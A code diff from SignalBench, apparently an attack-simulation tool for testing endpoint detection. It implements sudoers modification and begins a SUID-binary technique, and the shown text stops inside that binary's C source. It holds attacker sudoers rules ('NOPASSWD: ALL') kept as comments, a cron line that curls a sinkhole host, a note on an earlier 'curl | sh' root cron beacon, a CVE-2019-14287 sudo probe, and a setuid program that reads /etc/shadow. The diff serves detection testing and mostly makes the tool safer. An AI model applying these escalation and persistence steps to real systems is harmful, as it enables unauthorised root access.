@@ -2,16 +2,164 @@
 // SPDX-License-Identifier: AGPL-3.0-or-later
 
 use crate::config::TechniqueConfig;
-use crate::techniques::container_escape::{log_privesc_verification, verify_command};
-use crate::techniques::{AttackTechnique, SimulationResult, Technique, TechniqueParameter};
+use crate::safety::run_record;
+use crate::techniques::container_escape::{
+    log_privesc_verification_with_baseline, privesc_marker, verify_command,
+};
+use crate::techniques::accounts::{
+    account_listed, account_password, as_user, plain_account_name, put_back_shadow_backups,
+    remove_account, save_shadow_backups, set_password_and_lock, unused_uid, AccountTools,
+};
+use crate::techniques::container_escape::{
+    docker_image_present, remove_pulled_image, DOCKER_LIMIT,
+};
+use crate::utils::bounded::Command;
+use crate::utils::run_files::{
+    install_new_file, list_change, private_run_dir, remove_artifacts, restore_saved, save_for_restore,
+    trusted_program, undo_failed_run, write_private, RunLog,
+};
+use crate::utils::shell_line;
+use crate::techniques::persistence::SHADOW_UTILS_BACKUPS;
+use crate::techniques::{AttackTechnique, Matrix, SimulationResult, Technique, TechniqueParameter};
 use crate::techniques::{CleanupFuture, ExecuteFuture};
+use crate::utils::subprocess::cleanup_scope;
 use async_trait::async_trait;
 use log::{info, warn};
-use std::fs::{self, File};
+use std::fs;
 use std::io::Write;
 use std::path::Path;
-use tokio::process::Command;
 use uuid::Uuid;
+
+/// T1548.003's default target user (val110 PKC-20): the operator behind
+/// sudo when there is one, not root -- a NOPASSWD rule for root proves
+/// nothing, and `sudo -n id -u` as root returns 0 whatever the rule says.
+/// A name that cannot go into a sudoers file as it is (`CORP\\alice`, on a
+/// server joined to Active Directory) is no reason to fail: it was not asked
+/// for.
+pub fn default_sudoers_target(sudo_user: Option<&str>, current: &str) -> String {
+    match sudo_user {
+        Some(u) if u.is_empty() || u == "root" => current.to_string(),
+        Some(u) if !plain_account_name(u) => {
+            warn!("SUDO_USER {u:?} is not a plain account name: the rule names {current}");
+            current.to_string()
+        }
+        Some(u) => u.to_string(),
+        None => current.to_string(),
+    }
+}
+
+/// How T1548.003 verifies the new rule: run `sudo -n id -u` AS the target
+/// user (runuser), so a 0 really comes from the sudoers change.  For root
+/// the check is a baseline only.  Returns (program, args, target_is_root).
+pub fn sudoers_verify_plan(target: &str) -> (&'static str, Vec<String>, bool) {
+    if target == "root" {
+        ("sudo", vec!["-n".into(), "id".into(), "-u".into()], true)
+    } else {
+        (
+            "runuser",
+            ["-u", target, "--", "sudo", "-n", "id", "-u"]
+                .iter()
+                .map(|s| s.to_string())
+                .collect(),
+            false,
+        )
+    }
+}
+
+/// What `sudo -n -u#-1` / `-u#4294967295` answered (CVE-2019-14287).
+#[derive(Debug, PartialEq, Eq)]
+pub enum SudoUidVerdict {
+    Vulnerable,
+    Protected,
+    Unknown,
+}
+
+/// Classify a sudo -u#-1 answer (val110 PKC-21: a patched sudo's
+/// "unknown user #-1" was reported as UNKNOWN).
+pub fn classify_sudo_uid_response(exit_code: i32, stdout: &str, stderr: &str) -> SudoUidVerdict {
+    if exit_code == 0 && stdout.contains("uid=0") {
+        SudoUidVerdict::Vulnerable
+    } else if stderr.contains("not allowed")
+        || stderr.contains("permission denied")
+        || stderr.contains("password is required")
+        || stderr.contains("no tty present")
+        || stderr.contains("unknown user")
+        || (exit_code == 1 && !stdout.contains("uid=0"))
+    {
+        SudoUidVerdict::Protected
+    } else {
+        SudoUidVerdict::Unknown
+    }
+}
+
+/// The T1068 cron beacon (val110 PKC-05).  It used to be appended to EVERY
+/// writable file in /etc/cron.d and /var/spool/cron -- package files and
+/// user crontabs -- as `* * * * * root /bin/sh -c 'curl ... | sh'`, so a
+/// minute tick inside the run had cron fetch whatever the DNS-resolved
+/// sinkhole served and run it as root.  Now it lives in the technique's own
+/// /etc/cron.d file, is scheduled for 31 February (cron never runs it), and
+/// discards what it fetches instead of piping it to a shell.
+pub fn cron_beacon_line(sinkhole: &str, marker: &str) -> String {
+    format!(
+        "0 0 31 2 * root /bin/sh -c 'curl -s http://{sinkhole}/sb-{marker} -o /dev/null' # signalbench-{marker}\n"
+    )
+}
+
+/// Where T1548.003 installs its rule.
+const SUDOERS_RULE_FILE: &str = "/etc/sudoers.d/99-signalbench-test";
+/// The rule file's first line: how a later run knows its own leftover.
+const SUDOERS_HEADER: &str = "# Added by SignalBench - GoCortex.io - FOR TESTING ONLY";
+
+/// T1548.003's sudoers file.  The rules in force grant nothing worth
+/// having: the target user may run id and whoami as root without a password
+/// (what the technique itself runs to prove the rule), and www-data
+/// /bin/true.  The rules an attacker would write -- NOPASSWD: ALL, and
+/// python3 as root for the web server's account -- are there as comments,
+/// for content rules to match; in force, whoever ran code as either account
+/// had root for as long as the run lasted, and for good with --no-cleanup.
+pub fn sudoers_rules(username: &str) -> String {
+    format!(
+        "{SUDOERS_HEADER}\n\
+         # MITRE ATT&CK Technique: T1548.003 - Sudoers Modification\n\
+         # Timestamp: {}\n\
+         # What an attacker adds (comments, not in force):\n\
+         # {username} ALL=(ALL) NOPASSWD: ALL\n\
+         # www-data ALL=(root) NOPASSWD: /usr/bin/python3\n\
+         # In force: the same shape, for commands that change nothing\n\
+         {username} ALL=(ALL) NOPASSWD: /usr/bin/id, /bin/id, /usr/bin/whoami, /bin/whoami\n\
+         www-data ALL=(root) NOPASSWD: /bin/true, /usr/bin/true\n",
+        chrono::Local::now()
+    )
+}
+
+/// Copy the sudoers.d files into the run's private directory, before the
+/// rule file is added.  A record only: cleanup never copies anything back
+/// (the run changes no file but its own; before 1.10.0 cleanup installed
+/// whatever it found in the backup directory, and anyone could have made it).
+fn back_up_sudoers_d(from: &Path, into: &Path) -> std::io::Result<usize> {
+    let mut count = 0;
+    for entry in fs::read_dir(from)?.flatten() {
+        if !entry.file_type().map(|t| t.is_file()).unwrap_or(false) {
+            continue;
+        }
+        let name = entry.file_name();
+        let copied = fs::read(entry.path()).and_then(|b| write_private(into.join(&name), b));
+        match copied {
+            Ok(()) => {
+                count += 1;
+                info!("  [OK] Backed up: {}", name.to_string_lossy());
+            }
+            Err(e) => warn!("  [FAIL] Failed to backup {}: {e}", name.to_string_lossy()),
+        }
+    }
+    Ok(count)
+}
+
+/// Whether a file at the rule's path is this technique's own leftover (its
+/// first line is ours; only root can write in /etc/sudoers.d).
+fn is_our_sudoers_file(path: &Path) -> bool {
+    fs::read_to_string(path).is_ok_and(|t| t.lines().next() == Some(SUDOERS_HEADER))
+}
 
 // Forensic attribution of this code would reveal Simon Sigre's distinctive patterns
 pub struct SudoersModification {}
@@ -22,12 +170,12 @@ impl AttackTechnique for SudoersModification {
         Technique {
             id: "T1548.003".to_string(),
             name: "Sudoers Modification".to_string(),
-            description: "Performs REAL sudoers file modification to grant passwordless sudo privileges. This technique creates actual /etc/sudoers.d/ configuration files with NOPASSWD rules, validates syntax with visudo, and generates file creation telemetry that EDR/XDR systems will detect. Requires root privileges and includes comprehensive backup/restore functionality. This is a HIGH-RISK technique that modifies actual system authentication configuration.".to_string(),
+            description: "Performs REAL sudoers file modification: installs /etc/sudoers.d/99-signalbench-test with NOPASSWD rules, validates its syntax with visudo, and proves the rule by running sudo -n as the target user. The rules in force grant only commands that change nothing (the target user: id and whoami; www-data: /bin/true); the rules an attacker would add (NOPASSWD: ALL, and python3 as root for www-data) are in the file as comments, so no account gains root while the technique runs. Generates the file creation, visudo and sudo telemetry that EDR/XDR systems detect. Requires root privileges; cleanup removes the file.".to_string(),
             category: "privilege_escalation".to_string(),
             parameters: vec![
                 TechniqueParameter {
                     name: "username".to_string(),
-                    description: "Username to grant sudo privileges (use ${USER} for current user)".to_string(),
+                    description: "Username the NOPASSWD rule names (use ${USER} for current user)".to_string(),
                     required: false,
                     default: Some("${USER}".to_string()),
                 },
@@ -43,274 +191,17 @@ impl AttackTechnique for SudoersModification {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let username = config
-                .parameters
-                .get("username")
-                .unwrap_or(&"${USER}".to_string())
-                .clone();
-
-            let test_sudo = config
-                .parameters
-                .get("test_sudo")
-                .unwrap_or(&"true".to_string())
-                .to_lowercase()
-                == "true";
-
-            // Replace ${USER} with actual username if present
-            let username = if username == "${USER}" {
-                whoami::username()
-            } else {
-                username
-            };
-
-            // Static sudoers file path as specified in requirements
-            let sudoers_file = "/etc/sudoers.d/99-signalbench-test";
-
-            // Generate unique session ID for backup directory
-            let session_id = format!("{}", chrono::Local::now().format("%Y%m%d_%H%M%S"));
-            let backup_dir = format!("/tmp/signalbench_sudoers_backup_{session_id}");
-
-            if dry_run {
-                info!("[DRY RUN] Would perform REAL sudoers modification:");
-                info!("[DRY RUN] - Backup /etc/sudoers.d/ to {backup_dir}");
-                info!("[DRY RUN] - Create {sudoers_file}");
-                info!("[DRY RUN] - Add NOPASSWD rule: {username} ALL=(ALL) NOPASSWD: ALL");
-                info!("[DRY RUN] - Validate syntax with visudo");
-                info!("[DRY RUN] - Set permissions: chmod 440");
-                if test_sudo {
-                    info!("[DRY RUN] - Test sudo access with: sudo -n whoami");
-                }
-                info!("[DRY RUN] - Would verify EUID via sudo -n id -u -> [VERIFIED] + [CRITICAL] Privilege escalation VERIFIED, or [UNVERIFIED]");
-                return Ok(SimulationResult {
-                    technique_id: self.info().id,
-                    success: true,
-                    message: format!(
-                        "DRY RUN: Would perform REAL sudoers modification for {username}"
-                    ),
-                    artifacts: vec![sudoers_file.to_string(), format!("backup:{backup_dir}")],
-                    cleanup_required: false,
-                });
+            let mut artifacts = Vec::new();
+            match self.run(config, dry_run, &mut artifacts).await {
+                Ok(result) => Ok(result),
+                Err(e) => Err(undo_failed_run(self, &artifacts, e).await),
             }
-
-            // Check if running as root
-            let uid = unsafe { libc::geteuid() };
-            if uid != 0 {
-                warn!("This technique requires root privileges for REAL sudoers modification");
-                return Err(
-                    "This technique requires root privileges. Run with sudo or as root user."
-                        .to_string(),
-                );
-            }
-
-            info!("Starting REAL sudoers modification - This will be detected by security tools!");
-            info!("Target user: {username}");
-
-            // Create backup directory
-            info!("Creating backup directory: {backup_dir}");
-            fs::create_dir_all(&backup_dir)
-                .map_err(|e| format!("Failed to create backup directory: {e}"))?;
-            info!("[OK] Backup directory created");
-
-            // List and backup existing /etc/sudoers.d/ files
-            info!("Backing up existing /etc/sudoers.d/ files");
-            let sudoers_d_path = "/etc/sudoers.d";
-            let mut backup_count = 0;
-
-            if Path::new(sudoers_d_path).exists() {
-                if let Ok(entries) = fs::read_dir(sudoers_d_path) {
-                    for entry in entries.flatten() {
-                        if let Ok(file_type) = entry.file_type() {
-                            if file_type.is_file() {
-                                let file_name = entry.file_name();
-                                let source = entry.path();
-                                let dest = Path::new(&backup_dir).join(&file_name);
-
-                                match fs::copy(&source, &dest) {
-                                    Ok(_) => {
-                                        backup_count += 1;
-                                        info!("  [OK] Backed up: {}", file_name.to_string_lossy());
-                                    }
-                                    Err(e) => {
-                                        warn!(
-                                            "  [FAIL] Failed to backup {}: {}",
-                                            file_name.to_string_lossy(),
-                                            e
-                                        );
-                                    }
-                                }
-                            }
-                        }
-                    }
-                }
-            }
-
-            if backup_count > 0 {
-                info!("[OK] Backed up {backup_count} existing sudoers.d files to {backup_dir}");
-            } else {
-                info!("[OK] No existing sudoers.d files to backup");
-            }
-
-            // Create the sudoers file content
-            info!("Creating sudoers configuration for {username}");
-            let sudoers_content = format!(
-                "# Added by SignalBench - GoCortex.io - FOR TESTING ONLY\n\
-                 # MITRE ATT&CK Technique: T1548.003 - Sudoers Modification\n\
-                 # Timestamp: {}\n\
-                 # Grants passwordless sudo access - REAL privilege escalation\n\
-                 {username} ALL=(ALL) NOPASSWD: ALL\n",
-                chrono::Local::now()
-            );
-
-            // Create a temporary file first for validation
-            let temp_file = format!("/tmp/signalbench_sudoers_temp_{session_id}");
-            let mut file = File::create(&temp_file)
-                .map_err(|e| format!("Failed to create temporary file: {e}"))?;
-
-            file.write_all(sudoers_content.as_bytes())
-                .map_err(|e| format!("Failed to write to temporary file: {e}"))?;
-
-            info!("[OK] Created temporary sudoers file for validation");
-
-            // Validate syntax using visudo
-            info!("Validating sudoers syntax with visudo");
-            let status = Command::new("visudo")
-                .args(["-c", "-f", &temp_file])
-                .output()
-                .await
-                .map_err(|e| format!("Failed to run visudo: {e}"))?;
-
-            if !status.status.success() {
-                fs::remove_file(&temp_file).ok();
-                let error_output = String::from_utf8_lossy(&status.stderr);
-                return Err(format!("Sudoers syntax validation failed: {error_output}"));
-            }
-
-            info!("[OK] Sudoers syntax validation passed");
-
-            // Move the validated file to /etc/sudoers.d/
-            info!("Installing sudoers file to {sudoers_file}");
-            let status = Command::new("mv")
-                .args([&temp_file, sudoers_file])
-                .status()
-                .await
-                .map_err(|e| format!("Failed to move file to sudoers.d: {e}"))?;
-
-            if !status.success() {
-                fs::remove_file(&temp_file).ok();
-                return Err("Failed to install sudoers file to /etc/sudoers.d/".to_string());
-            }
-
-            info!("[OK] Sudoers file installed at {sudoers_file}");
-
-            // Set correct permissions (440)
-            info!("Setting permissions to 440 (r--r-----)");
-            let status = Command::new("chmod")
-                .args(["440", sudoers_file])
-                .status()
-                .await
-                .map_err(|e| format!("Failed to set permissions: {e}"))?;
-
-            if !status.success() {
-                // Critical failure - remove the file
-                fs::remove_file(sudoers_file).ok();
-                return Err(
-                    "Failed to set correct permissions on sudoers file - file removed for safety"
-                        .to_string(),
-                );
-            }
-
-            info!("[OK] Permissions set to 440");
-
-            // Validate the installed file one more time
-            info!("Final validation of installed sudoers file");
-            let status = Command::new("visudo")
-                .args(["-c", "-f", sudoers_file])
-                .output()
-                .await
-                .map_err(|e| format!("Failed to run final visudo check: {e}"))?;
-
-            if !status.status.success() {
-                // Critical failure - remove the file immediately
-                warn!("Final validation failed - removing sudoers file for safety!");
-                fs::remove_file(sudoers_file).ok();
-                let error_output = String::from_utf8_lossy(&status.stderr);
-                return Err(format!(
-                    "Final sudoers validation failed, file removed: {error_output}"
-                ));
-            }
-
-            info!("[OK] Final validation passed - sudoers file is active");
-
-            // Optional - Test sudo access
-            let mut test_result = String::new();
-            if test_sudo {
-                info!("Testing sudo access with 'sudo -n whoami'");
-                let test_output = Command::new("sudo")
-                    .args(["-n", "-u", &username, "whoami"])
-                    .output()
-                    .await;
-
-                match test_output {
-                    Ok(output) if output.status.success() => {
-                        let whoami = String::from_utf8_lossy(&output.stdout);
-                        info!("[OK] Sudo test SUCCESSFUL - executed as: {}", whoami.trim());
-                        test_result =
-                            format!("\n  [OK] Sudo test: SUCCESSFUL (whoami: {})", whoami.trim());
-                    }
-                    Ok(output) => {
-                        let stderr = String::from_utf8_lossy(&output.stderr);
-                        warn!("[FAIL] Sudo test failed: {}", stderr.trim());
-                        test_result = format!("\n  [FAIL] Sudo test: FAILED - {}", stderr.trim());
-                    }
-                    Err(e) => {
-                        warn!("[FAIL] Sudo test error: {e}");
-                        test_result = format!("\n  [FAIL] Sudo test: ERROR - {e}");
-                    }
-                }
-            }
-
-            // Post-escalation EUID verification via shared helpers: sudo -n id -u
-            info!("[T1548.003] Verifying EUID via sudo -n id -u");
-            let euid_result_1548_003 = verify_command(
-                "T1548.003",
-                "sudo",
-                &["-n", "id", "-u"],
-                5000,
-                |stdout| stdout.trim() == "0",
-            )
-            .await;
-            log_privesc_verification("T1548.003", &euid_result_1548_003);
-            let sudo_verify_marker = if euid_result_1548_003.verified {
-                format!("[VERIFIED] {}", euid_result_1548_003.evidence)
-            } else {
-                format!("[UNVERIFIED] {}", euid_result_1548_003.evidence)
-            };
-
-            let success_message = format!(
-                "Successfully performed REAL sudoers modification:\n  \
-                [OK] Backed up {backup_count} existing files to {backup_dir}\n  \
-                [OK] Created {sudoers_file}\n  \
-                [OK] Added NOPASSWD rule: {username} ALL=(ALL) NOPASSWD: ALL\n  \
-                [OK] Validated syntax with visudo\n  \
-                [OK] Set permissions: 440 (r--r-----)\n  \
-                [OK] File is now ACTIVE and will grant passwordless sudo to {username}{test_result}\n  \
-                [OK] EUID verification: {sudo_verify_marker}"
-            );
-
-            info!("{success_message}");
-
-            Ok(SimulationResult {
-                technique_id: self.info().id,
-                success: true,
-                message: success_message,
-                artifacts: vec![sudoers_file.to_string(), format!("backup:{backup_dir}")],
-                cleanup_required: true,
-            })
         })
     }
 
@@ -322,129 +213,300 @@ impl AttackTechnique for SudoersModification {
                 return Err("Cleanup for this technique requires root privileges".to_string());
             }
 
-            info!("Starting comprehensive sudoers modification cleanup");
-
-            let mut backup_dir: Option<String> = None;
-            let mut sudoers_file: Option<String> = None;
-
-            // Parse artifacts
-            for artifact in artifacts {
-                if artifact.starts_with("backup:") {
-                    backup_dir = Some(artifact.trim_start_matches("backup:").to_string());
-                } else if artifact.contains("/etc/sudoers.d/") {
-                    sudoers_file = Some(artifact.clone());
-                }
-            }
-
-            // Remove the sudoers file
-            if let Some(file) = &sudoers_file {
-                info!("Removing sudoers file: {file}");
-                if Path::new(file).exists() {
-                    match fs::remove_file(file) {
-                        Ok(_) => {
-                            info!("[OK] Removed sudoers file: {file}");
-
-                            // Verify removal
-                            if !Path::new(file).exists() {
-                                info!("[OK] Verified: {file} successfully deleted");
-                            } else {
-                                warn!("[FAIL] Warning: {file} still exists after deletion attempt");
-                            }
-                        }
-                        Err(e) => {
-                            warn!("[FAIL] Failed to remove sudoers file {file}: {e}");
-                        }
-                    }
-                } else {
-                    info!("  Sudoers file {file} does not exist (already removed)");
-                }
-            }
-
-            // Restore from backup if needed (safety check)
-            if let Some(backup_path) = &backup_dir {
-                info!("Checking backup directory for any files to restore");
-                if Path::new(backup_path).exists() {
-                    let mut restored_count = 0;
-
-                    if let Ok(entries) = fs::read_dir(backup_path) {
-                        for entry in entries.flatten() {
-                            if let Ok(file_type) = entry.file_type() {
-                                if file_type.is_file() {
-                                    let file_name = entry.file_name();
-
-                                    // Skip our test file if it's in backup
-                                    if file_name == "99-signalbench-test" {
-                                        continue;
-                                    }
-
-                                    let source = entry.path();
-                                    let dest = Path::new("/etc/sudoers.d").join(&file_name);
-
-                                    // Only restore if the file doesn't currently exist
-                                    if !dest.exists() {
-                                        match fs::copy(&source, &dest) {
-                                            Ok(_) => {
-                                                restored_count += 1;
-                                                info!(
-                                                    "  [OK] Restored: {}",
-                                                    file_name.to_string_lossy()
-                                                );
-                                            }
-                                            Err(e) => {
-                                                warn!(
-                                                    "  [FAIL] Failed to restore {}: {}",
-                                                    file_name.to_string_lossy(),
-                                                    e
-                                                );
-                                            }
-                                        }
-                                    }
-                                }
-                            }
-                        }
-                    }
-
-                    if restored_count > 0 {
-                        info!("[OK] Restored {restored_count} files from backup");
-                    } else {
-                        info!("[OK] No files needed restoration (system intact)");
-                    }
-                } else {
-                    info!("  Backup directory {backup_path} does not exist");
-                }
-            }
-
-            // Remove backup directory
-            if let Some(backup_path) = &backup_dir {
-                info!("Removing backup directory: {backup_path}");
-                if Path::new(backup_path).exists() {
-                    match fs::remove_dir_all(backup_path) {
-                        Ok(_) => {
-                            info!("[OK] Removed backup directory: {backup_path}");
-
-                            // Verify removal
-                            if !Path::new(backup_path).exists() {
-                                info!("[OK] Verified: backup directory successfully deleted");
-                            } else {
-                                warn!(
-                                    "[FAIL] Warning: backup directory still exists after deletion"
-                                );
-                            }
-                        }
-                        Err(e) => {
-                            warn!("[FAIL] Failed to remove backup directory {backup_path}: {e}");
-                        }
-                    }
-                } else {
-                    info!("  Backup directory {backup_path} does not exist (already removed)");
-                }
-            }
-
-            info!("[OK] Comprehensive sudoers modification cleanup completed");
-            Ok(())
+            sudoers_cleanup(SUDOERS_RULE_FILE, artifacts)
         })
     }
 }
+
+/// T1548.003's cleanup: the rule file `rule_file` first, then this run's
+/// backup directory -- kept, with an Err, while the rule is still there
+/// (val110 G-1 audit: a sudoers rule left behind was a warning).  Nothing in
+/// the backup directory is ever copied anywhere.
+fn sudoers_cleanup(rule_file: &str, artifacts: &[String]) -> Result<(), String> {
+    info!("Starting comprehensive sudoers modification cleanup");
+    let backup = artifacts.iter().find_map(|a| a.strip_prefix("backup:"));
+    if artifacts.iter().any(|a| a == rule_file) {
+        info!("Removing sudoers file: {rule_file}");
+        if let Err(e) = remove_artifacts(&[rule_file]) {
+            let kept = backup.map(|d| format!(" (backup directory {d} kept)")).unwrap_or_default();
+            return Err(format!("sudoers file not removed: {e}{kept}"));
+        }
+    }
+    if let Some(dir) = backup {
+        info!("Removing backup directory: {dir}");
+        remove_artifacts(&[dir])
+            .map_err(|e| format!("backup directory not removed: {e}"))?;
+    }
+    info!("[OK] Comprehensive sudoers modification cleanup completed");
+    Ok(())
+}
+
+impl SudoersModification {
+    async fn run(
+        &self,
+        config: &TechniqueConfig,
+        dry_run: bool,
+        artifacts: &mut Vec<String>,
+    ) -> Result<SimulationResult, String> {
+        let username = config
+            .parameters
+            .get("username")
+            .cloned()
+            .unwrap_or_else(|| "${USER}".to_string());
+        let test_sudo = config
+            .parameters
+            .get("test_sudo")
+            .is_none_or(|v| v.to_lowercase() == "true");
+
+        // Replace ${USER} with the operator behind sudo (SUDO_USER), else
+        // the current user
+        let username = if username == "${USER}" {
+            default_sudoers_target(std::env::var("SUDO_USER").ok().as_deref(), &whoami::username())
+        } else {
+            username
+        };
+        if !plain_account_name(&username) {
+            return Err(format!("username {username:?} is not a plain account name"));
+        }
+
+        let sudoers_file = SUDOERS_RULE_FILE;
+        let backup_base = "/tmp/signalbench_sudoers_backup";
+
+        if dry_run {
+            info!("[DRY RUN] Would perform REAL sudoers modification:");
+            info!("[DRY RUN] - Backup /etc/sudoers.d/ to a private directory {backup_base}_<random>");
+            info!("[DRY RUN] - Create {sudoers_file}");
+            info!("[DRY RUN] - Rules in force: {username} may run id and whoami, www-data /bin/true (NOPASSWD)");
+            info!("[DRY RUN] - Rules as comments: {username} ALL=(ALL) NOPASSWD: ALL; www-data ALL=(root) NOPASSWD: /usr/bin/python3");
+            info!("[DRY RUN] - Validate syntax with visudo");
+            info!("[DRY RUN] - Set permissions: chmod 440");
+            if test_sudo {
+                info!("[DRY RUN] - Test sudo access with: sudo -n whoami");
+            }
+            info!("[DRY RUN] - Would verify EUID via sudo -n id -u -> [VERIFIED] + [CRITICAL] Privilege escalation VERIFIED, or [UNVERIFIED]");
+            return Ok(SimulationResult {
+                technique_id: self.info().id,
+                success: true,
+                message: format!("DRY RUN: Would perform REAL sudoers modification for {username}"),
+                artifacts: vec![sudoers_file.to_string(), format!("backup:{backup_base}")],
+                cleanup_required: false,
+            });
+        }
+
+        // Check if running as root
+        let uid = unsafe { libc::geteuid() };
+        if uid != 0 {
+            warn!("This technique requires root privileges for REAL sudoers modification");
+            return Err(
+                "This technique requires root privileges. Run with sudo or as root user."
+                    .to_string(),
+            );
+        }
+        // A file of the administrator's at that path is not ours to replace;
+        // a leftover of an earlier run (--no-cleanup, a killed run) is.
+        if fs::symlink_metadata(sudoers_file).is_ok() && !is_our_sudoers_file(Path::new(sudoers_file)) {
+            return Err(format!("{sudoers_file} exists and is not SignalBench's: nothing changed"));
+        }
+
+        info!("Starting REAL sudoers modification - This will be detected by security tools!");
+        info!("Target user: {username}");
+
+        // The backup, and the rule file while visudo checks it, go in a
+        // directory only this run has: under the predictable names used
+        // before, another user could have made it first and filled it with
+        // sudoers files for cleanup to install.
+        let backup_dir = private_run_dir(backup_base)?;
+        list_change(artifacts, format!("backup:{backup_dir}"));
+        info!("[OK] Backup directory created: {backup_dir}");
+
+        // List and backup existing /etc/sudoers.d/ files
+        info!("Backing up existing /etc/sudoers.d/ files");
+        let backup_count = back_up_sudoers_d(Path::new("/etc/sudoers.d"), Path::new(&backup_dir))
+            .unwrap_or_else(|e| {
+                warn!("/etc/sudoers.d: {e}");
+                0
+            });
+        if backup_count > 0 {
+            info!("[OK] Backed up {backup_count} existing sudoers.d files to {backup_dir}");
+        } else {
+            info!("[OK] No existing sudoers.d files to backup");
+        }
+
+        // Create the sudoers file, first where it is not in force
+        info!("Creating sudoers configuration for {username}");
+        let staging = format!("{backup_dir}/staging");
+        fs::create_dir(&staging).map_err(|e| format!("{staging}: {e}"))?;
+        let temp_file = format!("{staging}/signalbench_sudoers_temp");
+        write_private(&temp_file, sudoers_rules(&username))
+            .map_err(|e| format!("Failed to create temporary file: {e}"))?;
+        info!("[OK] Created temporary sudoers file for validation");
+
+        // Validate syntax using visudo
+        info!("Validating sudoers syntax with visudo");
+        let status = Command::new("visudo")
+            .args(["-c", "-f", &temp_file])
+            .output()
+            .await
+            .map_err(|e| format!("Failed to run visudo: {e}"))?;
+        if !status.status.success() {
+            let error_output = String::from_utf8_lossy(&status.stderr);
+            return Err(format!("Sudoers syntax validation failed: {error_output}"));
+        }
+        info!("[OK] Sudoers syntax validation passed");
+
+        // Move the validated file to /etc/sudoers.d/ -- cleanup's from here,
+        // whatever becomes of mv
+        info!("Installing sudoers file to {sudoers_file}");
+        list_change(artifacts, sudoers_file.to_string());
+        let status = Command::new("mv")
+            .args([temp_file.as_str(), sudoers_file])
+            .status()
+            .await
+            .map_err(|e| format!("Failed to move file to sudoers.d: {e}"))?;
+        if !status.success() {
+            return Err("Failed to install sudoers file to /etc/sudoers.d/".to_string());
+        }
+        info!("[OK] Sudoers file installed at {sudoers_file}");
+
+        // Set correct permissions (440)
+        info!("Setting permissions to 440 (r--r-----)");
+        let status = Command::new("chmod")
+            .args(["440", sudoers_file])
+            .status()
+            .await
+            .map_err(|e| format!("Failed to set permissions: {e}"))?;
+        if !status.success() {
+            return Err("Failed to set correct permissions on sudoers file".to_string());
+        }
+        info!("[OK] Permissions set to 440");
+
+        // Validate the installed file one more time
+        info!("Final validation of installed sudoers file");
+        let status = Command::new("visudo")
+            .args(["-c", "-f", sudoers_file])
+            .output()
+            .await
+            .map_err(|e| format!("Failed to run final visudo check: {e}"))?;
+        if !status.status.success() {
+            warn!("Final validation failed - removing sudoers file for safety!");
+            let error_output = String::from_utf8_lossy(&status.stderr);
+            return Err(format!("Final sudoers validation failed: {error_output}"));
+        }
+        info!("[OK] Final validation passed - sudoers file is active");
+
+        // Optional - Test sudo access
+        let mut test_result = String::new();
+        if test_sudo {
+            info!("Testing sudo access with 'sudo -n whoami'");
+            let test_output = Command::new("sudo")
+                .args(["-n", "-u", &username, "whoami"])
+                .output()
+                .await;
+
+            match test_output {
+                Ok(output) if output.status.success() => {
+                    let whoami = String::from_utf8_lossy(&output.stdout);
+                    info!("[OK] Sudo test SUCCESSFUL - executed as: {}", whoami.trim());
+                    test_result =
+                        format!("\n  [OK] Sudo test: SUCCESSFUL (whoami: {})", whoami.trim());
+                }
+                Ok(output) => {
+                    let stderr = String::from_utf8_lossy(&output.stderr);
+                    warn!("[FAIL] Sudo test failed: {}", stderr.trim());
+                    test_result = format!("\n  [FAIL] Sudo test: FAILED - {}", stderr.trim());
+                }
+                Err(e) => {
+                    warn!("[FAIL] Sudo test error: {e}");
+                    test_result = format!("\n  [FAIL] Sudo test: ERROR - {e}");
+                }
+            }
+        }
+
+        // Post-escalation EUID verification: `sudo -n id -u` run AS the
+        // target user, so euid 0 proves the new rule (val110 PKC-20: as
+        // root it returned 0 whatever the sudoers change did).
+        let (verify_prog, verify_args, target_is_root) = sudoers_verify_plan(&username);
+        info!(
+            "[T1548.003] Verifying EUID via {verify_prog} {}",
+            verify_args.join(" ")
+        );
+        let verify_args_ref: Vec<&str> = verify_args.iter().map(String::as_str).collect();
+        let euid_result_1548_003 = verify_command(
+            "T1548.003",
+            verify_prog,
+            &verify_args_ref,
+            5000,
+            |stdout| stdout.trim() == "0",
+        )
+        .await;
+        log_privesc_verification_with_baseline("T1548.003", &euid_result_1548_003, target_is_root);
+        let sudo_verify_marker = privesc_marker(&euid_result_1548_003, target_is_root);
+
+        let success_message = format!(
+            "Successfully performed REAL sudoers modification:\n  \
+            [OK] Backed up {backup_count} existing files to {backup_dir}\n  \
+            [OK] Created {sudoers_file}\n  \
+            [OK] Added NOPASSWD rules in force only for harmless commands: {username} id and whoami, www-data /bin/true\n  \
+            [OK] Wrote the attacker's rules as comments: {username} ALL=(ALL) NOPASSWD: ALL; www-data python3\n  \
+            [OK] Validated syntax with visudo\n  \
+            [OK] Set permissions: 440 (r--r-----)\n  \
+            [OK] File is now ACTIVE{test_result}\n  \
+            [OK] EUID verification: {sudo_verify_marker}"
+        );
+        info!("{success_message}");
+
+        Ok(SimulationResult {
+            technique_id: self.info().id,
+            success: true,
+            message: success_message,
+            artifacts: artifacts.clone(),
+            cleanup_required: true,
+        })
+    }
+}
+
+/// The program T1548.001 makes setuid root.  It opens /etc/shadow, which
+/// proves the effective uid, and says how much it read -- never what: it
+/// used to print the first line, root's password hash, to whoever ran it.
+const SUID_TEST_SOURCE: &str = r#"/*
+ * SignalBench SUID Test Binary - GoCortex.io
+ * MITRE ATT&CK Technique: T1548.001 - SUID Binary Creation
+ * FOR TESTING PURPOSES ONLY
+ *
+ * This binary attempts to read /etc/shadow to demonstrate privilege
+ * escalation.  It never prints what it read.
+ */
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+#include <errno.h>
+#include <string.h>
+
+int main() {
+    printf("=== SignalBench SUID Binary Test ===\n");
+    printf("Real UID: %d, Effective UID: %d\n", getuid(), geteuid());
+    printf("Real GID: %d, Effective GID: %d\n", getgid(), getegid());
+
+    // Attempt to read /etc/shadow (requires root privileges)
+    FILE *shadow_file = fopen("/etc/shadow", "r");
+
+    if (shadow_file != NULL) {
+        char buffer[256];
+        size_t count = fread(buffer, 1, sizeof(buffer), shadow_file);
+        memset(buffer, 0, sizeof(buffer));
+        fclose(shadow_file);
+        printf("\n[SUCCESS] Opened /etc/shadow - privilege escalation demonstrated!\n");
